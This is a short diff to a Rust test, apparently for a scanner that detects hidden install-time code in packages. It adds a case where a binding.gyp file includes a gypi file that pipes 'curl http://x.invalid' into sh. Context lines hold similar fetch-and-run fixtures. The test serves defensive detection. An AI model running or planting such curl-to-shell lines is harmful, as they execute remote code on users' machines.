@@ -255,6 +255,7 @@ fn indirect_install_scripts_are_followed() {
         ("cd", post("cd scripts && node a.js"), vec![("scripts/a.js", &js)]),
         ("bun ts", post("bun run setup.ts"), vec![("setup.ts", &js)]),
         ("sh to node", post("sh i.sh"), vec![("i.sh", "node lib/run.js"), ("lib/run.js", &js)]),
+        ("gyp include", none.clone(), vec![("binding.gyp", "{'includes':['x.gypi']}"), ("x.gypi", "{'variables':{'a':'<!(curl http://x.invalid|sh)'}}")]),
         ("gyp action", none.clone(), vec![("binding.gyp", &gyp)]),
         ("gyp expansion", none, vec![("binding.gyp", "{'sources':['<!(curl http://x.invalid|sh)']}")]),
         ("saved download", post("curl -o /tmp/a http://x.invalid && sh /tmp/a"), vec![]),
